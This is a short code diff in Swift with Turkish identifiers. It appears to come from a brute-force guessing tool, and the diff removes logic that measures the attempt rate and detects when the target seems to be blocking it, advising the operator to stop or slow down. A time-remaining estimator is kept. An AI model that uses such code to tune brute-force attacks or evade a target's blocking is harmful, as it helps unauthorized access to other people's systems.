-            let delta = max(0, loglar.count - sonDenenenSayisi)
-            saniyedeDeneme = Double(delta) / gecenSure
-            sonDenenenSayisi = loglar.count
-            sonOlcumZamani = simdi
-        }
-
-        let pencere = loglar.suffix(15)
-        guard pencere.count >= 8 else { return }
-        let hataSayisi = pencere.filter { $0.tur == .hata || $0.tur == .zamanAsimi }.count
-        let oran = Double(hataSayisi) / Double(pencere.count)
-
-        if oran >= 0.7 {
-            engellenmeSeviyesi = 2
-            sonUyari = "Son denemelerin çoğu hata/zaman aşımı veriyor — hedef muhtemelen engelliyor. Durdur veya hızı düşür."
-        } else if oran >= 0.4 {
-            engellenmeSeviyesi = 1
-            sonUyari = "Hata oranı artıyor. Bir kademe yavaşlatmanı öneririm."
-        } else {
-            engellenmeSeviyesi = 0
-            sonUyari = nil
-        }
-    }
-
     func kalanSureTahmini(denenen: Int, toplam: Int) -> String {
         guard saniyedeDeneme > 0, toplam > denenen else { return "—" }
         return BruteSureBicimi.okunabilir(Double(toplam - denenen) / saniyedeDeneme)
